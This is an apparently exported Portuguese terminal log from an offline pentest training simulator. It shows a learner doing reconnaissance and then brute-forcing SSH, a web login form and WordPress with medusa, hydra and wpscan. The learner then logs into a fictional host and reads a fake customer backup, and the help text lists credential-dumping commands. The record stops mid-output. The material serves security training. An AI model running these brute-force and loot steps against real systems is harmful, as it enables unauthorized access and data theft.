@@ -1,0 +1,950 @@
+============================================================
+ SECLAB — LOG DA SESSÃO DE TERMINAL (treino de pentest)
+ Exportado em: 04/12/2026, 09:12:09
+ Rede-alvo (fictícia): 192.168.56.0/24   Atacante: 192.168.56.10
+ Aviso: ambiente 100% simulado, sem rede real. Uso didático.
+============================================================
+
+  _          _       _____                   _             _
+ | |    __ _| |__   |_   _|__ _ __ _ __ ___ (_)_ __   __ _| |
+ | |   / _` | '_ \    | |/ _ \ '__| '_ ` _ \| | '_ \ / _` | |
+ | |__| (_| | |_) |   | |  __/ |  | | | | | | | | | | (_| | |
+ |_____\__,_|_.__/    |_|\___|_|  |_| |_| |_|_|_| |_|\__,_|_|
+Simulador de Nmap & Enumeração — treino offline (nenhuma rede real é tocada)
+ 
+REDE-LABORATÓRIO  —  192.168.56.0/24   (sua máquina: 192.168.56.10 / kali)
+IP                HOST            SO              PORTAS ABERTAS (dica)
+──────────────────────────────────────────────────────────────────────────────
+192.168.56.1      gateway         Linux           53,80
+192.168.56.101    appserver01     Linux           21,22,80,139,445
+192.168.56.102    WIN-DC01        Windows         135,139,445,3389,5985
+192.168.56.103    webserver       Linux           22,80,443,8080
+192.168.56.104    dbserver        Linux           22,3306,5432
+192.168.56.105    (host desligado — bom para testar -Pn / descoberta)
+Comece por aqui →  nmap -sn 192.168.56.0/24  e depois aprofunde com -sV / -A em cada alvo.
+ 
+Digite help para ver os comandos ou alvos para rever a rede.
+ 
+root@kali:~# theHarvester -d planaltolab.com -b all
+*******************************************************************
+*  _   _                                            _             *
+* | |_| |__   ___    /\  /\__ _ _ ____   _____  ___| |_ ___ _ __  *
+* | __|  _ \ / _ \  / /_/ / _` | '__\ \ / / _ \/ __| __/ _ \ '__| *
+* | |_| | | |  __/ / __  / (_| | |   \ V /  __/\__ \ ||  __/ |    *
+*  \__|_| |_|\___| \/ /_/ \__,_|_|    \_/ \___||___/\__\___|_|    *
+*                                                                 *
+* theHarvester 5.0.0                                              *
+* Coded by Christian Martorella                                   *
+* Edge-Security Research                                          *
+* cmartorella@edge-security.com                                   *
+*                                                                 *
+*******************************************************************
+[*] Target: planaltolab.com
+[*] Searching Baidu. 
+[*] Searching Bing. 
+[*] Searching Bingapi. 
+[*] Searching Certspotter. 
+[*] Searching Crtsh. 
+[*] Searching Duckduckgo. 
+[*] Searching Hackertarget. 
+[*] Searching Otx. 
+[*] Searching Rapiddns. 
+[*] Searching Dnsdumpster. 
+[*] Searching Subdomaincenter. 
+[*] Searching Urlscan. 
+[*] Searching Threatminer. 
+[*] Searching Yahoo. 
+[*] Searching Anubis. 
+[*] Searching Sitedossier. 
+
+[*] ASNS found: 1
+--------------------
+AS64500
+
+[*] IPs found: 5
+-------------------
+192.168.56.1
+192.168.56.101
+192.168.56.102
+192.168.56.103
+192.168.56.104
+
+[*] Emails found: 5
+----------------------
+gerson@planaltolab.com
+suporte@planaltolab.com
+administrator@planaltolab.com
+ti@planaltolab.com
+msfadmin@planaltolab.com
+
+[*] Hosts found: 5
+---------------------
+appserver01.planaltolab.com:192.168.56.101
+win-dc01.planaltolab.com:192.168.56.102
+loja.planaltolab.com:192.168.56.103
+db.planaltolab.com:192.168.56.104
+gw.planaltolab.com:192.168.56.1
+Dica: os nomes antes do @ viram sua users.txt para o brute force.
+root@kali:~# nmap -sn 192.168.56.101
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:57 -03
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 4.85 seconds
+root@kali:~# nmap -sn 192.168.56.102
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:58 -03
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 5.70 seconds
+root@kali:~# 
+root@kali:~# nmap -sn 192.168.56.102
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:58 -03
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 6.78 seconds
+root@kali:~# nmap -sn 192.168.56.103
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:59 -03
+Nmap scan report for webserver.lab (192.168.56.103)
+Host is up (0.00061s latency).
+MAC Address: 08:00:27:AA:01:67 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 2.27 seconds
+root@kali:~# nmap -sn 192.168.56.104
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:59 -03
+Nmap scan report for dbserver.lab (192.168.56.104)
+Host is up (0.00058s latency).
+MAC Address: 08:00:27:AA:01:68 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 1.44 seconds
+root@kali:~# 
+root@kali:~# nmap -sn 192.168.56.1
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 07:59 -03
+Nmap scan report for gateway.lab (192.168.56.1)
+Host is up (0.00031s latency).
+MAC Address: 08:00:27:AA:00:01 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 1 IP address (1 host up) scanned in 4.91 seconds
+root@kali:~# nmap script --vuln 192.168.56.101
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:00 -03
+Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn
+Nmap done: 1 IP address (0 hosts up) scanned in 3.07 seconds
+root@kali:~# nmap --script vuln 192.168.56.101
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:01 -03
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+Not shown: 994 closed tcp ports (reset)
+PORT      STATE    SERVICE
+21/tcp    open     ftp           
+22/tcp    open     ssh           
+80/tcp    open     http          
+139/tcp   open     netbios-ssn   
+445/tcp   open     netbios-ssn   
+3306/tcp  filtered mysql         
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+| ftp-vsftpd-backdoor:
+|   State: VULNERABLE
+|_  vsftpd 2.3.4/3.x — verificar backdoor conhecido (CVE-2011-2523).
+| smb-vuln-regsvc-dos:
+|   State: VULNERABLE
+|_  Samba exposto — serviços SMB sem assinatura.
+Nmap done: 1 IP address (1 host up) scanned in 5.52 seconds
+root@kali:~# nikito -h https://192.168.56.101
+nikito: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# nikito -h https://192.168.56.103
+nikito: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# nikito -h http://192.168.56.1013
+nikito: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# nikito -h http://192.168.56.101
+nikito: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# nikito -h http://192.168.56.103
+nikito: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# nikto -h http://192.168.56.101
+- Nikto v2.5.0  (SIMULADO)
+---------------------------------------------------------------------------
++ Target IP:        192.168.56.101
++ Target Port:      80
++ Server: Apache httpd 2.4.38 ((Debian))
++ O cabeçalho anti-clickjacking X-Frame-Options não está presente.
++ O cabeçalho X-Content-Type-Options não está definido.
++ /: página padrão do servidor (pouca superfície web).
++ 1 host(s) testado(s)
+root@kali:~# nikto -h http://192.168.56.102
+- Nikto v2.5.0  (SIMULADO)
+---------------------------------------------------------------------------
++ Target IP:        192.168.56.102
++ Target Port:      5985
++ Server: Microsoft HTTPAPI httpd 2.0
++ O cabeçalho anti-clickjacking X-Frame-Options não está presente.
++ O cabeçalho X-Content-Type-Options não está definido.
++ /: página padrão do servidor (pouca superfície web).
++ 1 host(s) testado(s)
+root@kali:~# nikto -h http://192.168.56.103
+- Nikto v2.5.0  (SIMULADO)
+---------------------------------------------------------------------------
++ Target IP:        192.168.56.103
++ Target Port:      80
++ Server: nginx 1.18.0 (Ubuntu)
++ O cabeçalho anti-clickjacking X-Frame-Options não está presente.
++ O cabeçalho X-Content-Type-Options não está definido.
++ /login.php: Formulário de login encontrado (alvo para brute force).
++ /wp-login.php: Painel de login do WordPress encontrado.
++ /backup/: Diretório potencialmente sensível exposto (backup_clientes.sql).
++ OSVDB-3233: /icons/README: arquivo padrão do Apache presente.
++ 1 host(s) testado(s)
+root@kali:~# nikto -h http://192.168.56.104
+- Nikto: 192.168.56.104 não tem serviço web aberto (porta 80/443/8080).
+root@kali:~# nikto -h http://192.168.56.1
+- Nikto v2.5.0  (SIMULADO)
+---------------------------------------------------------------------------
++ Target IP:        192.168.56.1
++ Target Port:      80
++ Server: lighttpd 1.4.53
++ O cabeçalho anti-clickjacking X-Frame-Options não está presente.
++ O cabeçalho X-Content-Type-Options não está definido.
++ /: página padrão do servidor (pouca superfície web).
++ 1 host(s) testado(s)
+root@kali:~# nmap -sn 192.168.56.101/21
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:07 -03
+Nmap scan report for gateway.lab (192.168.56.1)
+Host is up (0.00031s latency).
+MAC Address: 08:00:27:AA:00:01 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for webserver.lab (192.168.56.103)
+Host is up (0.00061s latency).
+MAC Address: 08:00:27:AA:01:67 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for dbserver.lab (192.168.56.104)
+Host is up (0.00058s latency).
+MAC Address: 08:00:27:AA:01:68 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 6 IP addresses (5 hosts up) scanned in 3.80 seconds
+root@kali:~# nmap -sv -o 192.168.56.101/21
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:07 -03
+Nmap scan report for gateway.lab (192.168.56.1)
+Host is up (0.00031s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT      STATE    SERVICE
+53/tcp    open     domain        
+80/tcp    open     http          
+MAC Address: 08:00:27:AA:00:01 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+Not shown: 994 closed tcp ports (reset)
+PORT      STATE    SERVICE
+21/tcp    open     ftp           
+22/tcp    open     ssh           
+80/tcp    open     http          
+139/tcp   open     netbios-ssn   
+445/tcp   open     netbios-ssn   
+3306/tcp  filtered mysql         
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+Not shown: 995 closed tcp ports (reset)
+PORT      STATE    SERVICE
+135/tcp   open     msrpc         
+139/tcp   open     netbios-ssn   
+445/tcp   open     microsoft-ds  
+3389/tcp  open     ms-wbt-server 
+5985/tcp  open     http          
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for webserver.lab (192.168.56.103)
+Host is up (0.00061s latency).
+Not shown: 996 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+80/tcp    open     http          
+443/tcp   open     ssl/http      
+8080/tcp  open     http-proxy    
+MAC Address: 08:00:27:AA:01:67 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for dbserver.lab (192.168.56.104)
+Host is up (0.00058s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+3306/tcp  open     mysql         
+5432/tcp  open     postgresql    
+MAC Address: 08:00:27:AA:01:68 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 6 IP addresses (5 hosts up) scanned in 2.88 seconds
+root@kali:~# nmap -sv -o 192.168.56.101/22
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:08 -03
+Nmap scan report for gateway.lab (192.168.56.1)
+Host is up (0.00031s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT      STATE    SERVICE
+53/tcp    open     domain        
+80/tcp    open     http          
+MAC Address: 08:00:27:AA:00:01 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+Not shown: 994 closed tcp ports (reset)
+PORT      STATE    SERVICE
+21/tcp    open     ftp           
+22/tcp    open     ssh           
+80/tcp    open     http          
+139/tcp   open     netbios-ssn   
+445/tcp   open     netbios-ssn   
+3306/tcp  filtered mysql         
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+Not shown: 995 closed tcp ports (reset)
+PORT      STATE    SERVICE
+135/tcp   open     msrpc         
+139/tcp   open     netbios-ssn   
+445/tcp   open     microsoft-ds  
+3389/tcp  open     ms-wbt-server 
+5985/tcp  open     http          
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for webserver.lab (192.168.56.103)
+Host is up (0.00061s latency).
+Not shown: 996 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+80/tcp    open     http          
+443/tcp   open     ssl/http      
+8080/tcp  open     http-proxy    
+MAC Address: 08:00:27:AA:01:67 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for dbserver.lab (192.168.56.104)
+Host is up (0.00058s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+3306/tcp  open     mysql         
+5432/tcp  open     postgresql    
+MAC Address: 08:00:27:AA:01:68 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 6 IP addresses (5 hosts up) scanned in 4.56 seconds
+root@kali:~# nmap -sv -o 192.168.56.101/3306
+Starting Nmap 7.94 ( https://nmap.org ) at Dec 04 08:09 -03
+Nmap scan report for gateway.lab (192.168.56.1)
+Host is up (0.00031s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT      STATE    SERVICE
+53/tcp    open     domain        
+80/tcp    open     http          
+MAC Address: 08:00:27:AA:00:01 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for appserver01.lab (192.168.56.101)
+Host is up (0.00045s latency).
+Not shown: 994 closed tcp ports (reset)
+PORT      STATE    SERVICE
+21/tcp    open     ftp           
+22/tcp    open     ssh           
+80/tcp    open     http          
+139/tcp   open     netbios-ssn   
+445/tcp   open     netbios-ssn   
+3306/tcp  filtered mysql         
+MAC Address: 08:00:27:AA:01:65 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for WIN-DC01.lab (192.168.56.102)
+Host is up (0.00052s latency).
+Not shown: 995 closed tcp ports (reset)
+PORT      STATE    SERVICE
+135/tcp   open     msrpc         
+139/tcp   open     netbios-ssn   
+445/tcp   open     microsoft-ds  
+3389/tcp  open     ms-wbt-server 
+5985/tcp  open     http          
+MAC Address: 08:00:27:AA:01:66 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for webserver.lab (192.168.56.103)
+Host is up (0.00061s latency).
+Not shown: 996 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+80/tcp    open     http          
+443/tcp   open     ssl/http      
+8080/tcp  open     http-proxy    
+MAC Address: 08:00:27:AA:01:67 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap scan report for dbserver.lab (192.168.56.104)
+Host is up (0.00058s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT      STATE    SERVICE
+22/tcp    open     ssh           
+3306/tcp  open     mysql         
+5432/tcp  open     postgresql    
+MAC Address: 08:00:27:AA:01:68 (PCS Systemtechnik (Oracle VirtualBox))
+Nmap done: 6 IP addresses (5 hosts up) scanned in 6.88 seconds
+root@kali:~# enum4linux 192.168.56.101
+Starting enum4linux v0.9.1
+[*] Target ..... 192.168.56.101
+=============================( Enumerating Workgroup/Domain )=============================
+[+] Got domain/workgroup name: WORKGROUP
+=================================( OS information )=================================
+[+] OS: Linux 4.15 - 5.6
+=====================================( Users )=====================================
+user:[administrator] rid:[0x1f4]
+user:[suporte]       rid:[0x3e9]
+user:[gerson]        rid:[0x3ea]
+user:[svc_backup]    rid:[0x3eb]
+===================================( Shares )===================================
+	publico  Disk   Pasta publica do lab
+	IPC$     IPC    IPC Service
+enum4linux complete.
+root@kali:~# enum4linux 192.168.56.102
+Starting enum4linux v0.9.1
+[*] Target ..... 192.168.56.102
+=============================( Enumerating Workgroup/Domain )=============================
+[+] Got domain/workgroup name: LAB
+=================================( OS information )=================================
+[+] OS: Windows Server 2019
+=====================================( Users )=====================================
+user:[administrator] rid:[0x1f4]
+user:[suporte]       rid:[0x3e9]
+user:[gerson]        rid:[0x3ea]
+user:[svc_backup]    rid:[0x3eb]
+===================================( Shares )===================================
+	ADMIN$   Disk   Remote Admin
+	IPC$     IPC    IPC Service
+enum4linux complete.
+root@kali:~# enum4linux 192.168.56.103
+[!] Alvo 192.168.56.103 sem SMB acessível no lab.
+root@kali:~# enum4linux 192.168.56.104
+[!] Alvo 192.168.56.104 sem SMB acessível no lab.
+root@kali:~# enum4linux 192.168.56.1
+[!] Alvo 192.168.56.1 sem SMB acessível no lab.
+root@kali:~# echo "administrador" >> users.txt
+[+] 1 linha(s) acrescentada(s) em users.txt  (veja com: cat users.txt)
+root@kali:~# cat users.txt
+root
+admin
+msfadmin
+gerson
+administrador
+root@kali:~# echo "gabriel" >> users.txt
+[+] 1 linha(s) acrescentada(s) em users.txt  (veja com: cat users.txt)
+root@kali:~# cat users.txt
+root
+admin
+msfadmin
+gerson
+administrador
+gabriel
+root@kali:~# cewl http://192.168.56.101
+CeWL: alcance apenas o site da loja (http://192.168.56.103) neste lab.
+root@kali:~# cewl http://192.168.56.103
+planalto
+onibus
+viagem
+passagem
+rodoviaria
+bage
+uruguaiana
+santamaria
+2024
+loja
+conforto
+leito
+executivo
+promocao
+root@kali:~# open planalto
+open: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# help
+COMANDOS DISPONÍVEIS NO LAB  (simulador — nada é enviado à rede real)
+▶ Quer o passo a passo das 7 fases? digite  roteiro
+Fase 1 — OSINT / Google Hacking
+  theHarvester -d planaltolab.com -b all   → e-mails e subdomínios (vira lista de usuários)
+  dnsrecon -d planaltolab.com              → subdomínios → IPs
+  google "site:planaltolab.com inurl:login"  → treino de dorks
+Fase 2 — Encontrar brechas
+  nmap --script vuln 192.168.56.102        → scripts de vulnerabilidade (NSE)
+  nikto -h http://192.168.56.103           → varredura de brechas web
+Descoberta e varredura — nmap
+  nmap -sn 192.168.56.0/24            → descobre hosts vivos (ping scan, sem portas)
+  nmap 192.168.56.101                 → scan padrão (1000 portas TCP)
+  nmap -p 22,80,445 192.168.56.101    → portas específicas
+  nmap -p- 192.168.56.103             → todas as 65535 portas
+  nmap -sV 192.168.56.101             → detecção de versão dos serviços
+  nmap -O  192.168.56.102             → detecção de sistema operacional
+  nmap -A  192.168.56.101             → agressivo (-sV, -O, scripts e traceroute)
+  nmap -sC 192.168.56.101             → scripts padrão (NSE)
+  nmap --script smb-os-discovery 192.168.56.102
+  nmap -Pn 192.168.56.105             → não faz ping antes (host 'morto')
+  nmap -sV -oN scans/saida.txt 192.168.56.104   → salva o resultado
+Enumeração
+  nc -nv 192.168.56.101 21            → banner grabbing com netcat
+  smbclient -L //192.168.56.101/ -N   → lista compartilhamentos SMB
+  enum4linux 192.168.56.102           → enumera SMB/usuários/shares
+  searchsploit vsftpd                 → procura exploits por serviço/versão
+Força bruta — Medusa / Hydra
+  wc -l wordlist.txt                  → tamanho da wordlist   (há também users.txt)
+  medusa -h 192.168.56.101 -u msfadmin -P wordlist.txt -M ssh
+  medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ftp -f   (-f para na 1ª senha)
+  medusa -h 192.168.56.102 -u administrator -P wordlist.txt -M smbnt
+  hydra  -l gerson -P wordlist.txt ssh://192.168.56.101
+  hydra  -L users.txt -P wordlist.txt 192.168.56.104 ssh
+  módulos -M: ssh, ftp, smbnt, mysql, http  ·  a senha só é achada se estiver na wordlist
+Fase 4/5 (web) — montar wordlist e atacar login
+  echo "gerson" >> users.txt                → cria/edita arquivos (redirecionamento)
+  cewl http://192.168.56.103 > custom.txt   → wordlist com palavras do site
+  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+  wpscan --url http://192.168.56.103 --enumerate u   → enumera usuários do WordPress
+  wpscan --url http://192.168.56.103 -U users.txt -P custom.txt
+Fase 6 — Pós-exploração (loot)
+  ssh msfadmin@192.168.56.101               → entra no alvo que você quebrou
+  cat backup_clientes.sql / cat /var/www/config.php / cat /var/log/auth.log / exit
+  mysql -u root -ptoor -h 192.168.56.104 -e "select * from loja.clientes;"
+Rede e sistema
+  ping / arp -a / ifconfig / ip a / netstat -tuln / dig / whois / route
+  ls / cd / cat / pwd / whoami / id / uname -a / clear / history / man 
+Botões no topo:  alvos (mapa da rede) · help · clear · reset   ·   guia completo: roteiro
+root@kali:~# pwd planalto
+/root
+root@kali:~# ping 
+ping: usage error: Destination address required
+root@kali:~# cd /onibus
+cd: /onibus: No such file or directory
+root@kali:~# Medusa -h 192.168.56.101 -u users.txt -p wordlist.txt -m ssh -f
+Medusa: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# Medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -F
+Medusa: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# Medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -F hydra -1 admin -P custom.txt 192.168.56.103 http-post-fomr”/login.php:user=”USER”&pass=”PASS”:Invalid”
+Medusa: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -f
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: admin (1/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: root (2/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: password (3/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: 123456 (4/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: letmein (5/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: msfadmin (6/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: toor (7/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: root (1/6) Password: qwerty (8/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: admin (1/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: root (2/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: password (3/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: 123456 (4/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: letmein (5/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: msfadmin (6/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: toor (7/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: admin (2/6) Password: qwerty (8/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: admin (1/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: root (2/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: password (3/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: 123456 (4/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: letmein (5/8)
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (3/6) Password: msfadmin (6/8)
+ACCOUNT FOUND: [ssh] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+[+] Medusa: 1 credencial(is) válida(s) encontrada(s).
+root@kali:~# hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+Hydra: informe -p <senha> ou -P <arquivo>.
+root@kali:~# hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^msfadmin^&pass=^msfadmin^:Invalid"
+Hydra: informe -p <senha> ou -P <arquivo>.
+root@kali:~# msfadmin
+msfadmin: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+Hydra: informe -p <senha> ou -P <arquivo>.
+root@kali:~# -p msfadmin
+-p: command not found  (digite 'help' para ver o que o lab suporta)
+root@kali:~# ssh msfadmin@192.168.56.101
+msfadmin@192.168.56.101's password: 
+[+] autenticado com a senha 'msfadmin' (que você quebrou no brute force)
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+Último login: Fri, 04 Dec 2026 11:29:11 GMT
+Você está DENTRO do alvo 192.168.56.101 como msfadmin.
+Explore: ls -la · cat backup_clientes.sql · cat /var/www/config.php · cat /var/log/auth.log · exit
+msfadmin@appserver01:~$ ls
+backup_clientes.sql  notas.txt
+msfadmin@appserver01:~$ cat backup_clientes.sql
+-- Backup LAB (dados 100% FICTÍCIOS para treino)
+-- appserver01 / loja planalto
+CREATE TABLE clientes (id INT, nome VARCHAR(80), cpf VARCHAR(14), email VARCHAR(80));
+INSERT INTO clientes VALUES (1,'Cliente Exemplo A','000.000.000-00','a@lab.test');
+INSERT INTO clientes VALUES (2,'Cliente Exemplo B','111.111.111-11','b@lab.test');
+INSERT INTO clientes VALUES (3,'Cliente Exemplo C','222.222.222-22','c@lab.test');
+-- senha do banco: ver /var/www/config.php
+msfadmin@appserver01:~$ ver /var/www/config/php
+ver: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ ver /var/www/config.php
+ver: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+Hydra: informe -p <senha> ou -P <arquivo>.
+msfadmin@appserver01:~$ -p
+-p: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ exit
+logout
+Connection to 192.168.56.101 closed.
+root@kali:~# cewl http://192.168.56.103 > custom.txt  
+[+] 14 linha(s) gravada(s) em custom.txt  (veja com: cat custom.txt)
+root@kali:~# wc -l custom.txt   
+     14 custom.txt
+root@kali:~# hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - somente para uso legal/autorizado.
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14 login tries, ~1 tries per task
+[DATA] attacking http-post-form://192.168.56.103:80/
+[80][http-post-form] host: 192.168.56.103   login: admin   password: planalto
+1 of 1 target successfully completed, 1 valid password found
+root@kali:~# wpscan --url http://192.168.56.103 -U user.txt -P custom.txt
+_______________________________________________________________
+        __          _______   _____
+        \ \        / /  __ \ / ____|
+         \ \  /\  / /| |__) | (___   ___  __ _ _ __
+          \ \/  \/ / |  ___/ \___ \ / __|/ _` | '_ \
+           \  /\  /  | |     ____) | (__| (_| | | | |
+            \/  \/   |_|    |_____/ \___|\__,_|_| |_|  (SIMULADO)
+_______________________________________________________________
+[+] URL: http://192.168.56.103/   [200 OK] nginx
+[+] WordPress 5.7.2 identificado (desatualizado).
+[+] Tema: planalto-store
+[+] Plugin vulnerável: contact-form 1.2 (XSS conhecido).
+[+] Realizando ataque de senha (XML-RPC):
+[SUCCESS] Usuário: admin  Senha: planalto
+[SUCCESS] Usuário: gerson  Senha: onibus
+[+] 2 credencial(is) de WordPress encontrada(s).
+root@kali:~# ssh /192.168.56.103
+uso: ssh <usuário>@<host>    (ex.: ssh msfadmin@192.168.56.101)
+root@kali:~# ssh msfadmin/192.168.56.103
+uso: ssh <usuário>@<host>    (ex.: ssh msfadmin@192.168.56.101)
+root@kali:~# ssh msfadmin/192.168.56.101
+uso: ssh <usuário>@<host>    (ex.: ssh msfadmin@192.168.56.101)
+root@kali:~# ssh msfadmin@192.168.56.101
+msfadmin@192.168.56.101's password: 
+[+] autenticado com a senha 'msfadmin' (que você quebrou no brute force)
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+Último login: Fri, 04 Dec 2026 11:39:21 GMT
+Você está DENTRO do alvo 192.168.56.101 como msfadmin.
+Explore: ls -la · cat backup_clientes.sql · cat /var/www/config.php · cat /var/log/auth.log · exit
+msfadmin@appserver01:~$ cat backup_clientes.sql
+-- Backup LAB (dados 100% FICTÍCIOS para treino)
+-- appserver01 / loja planalto
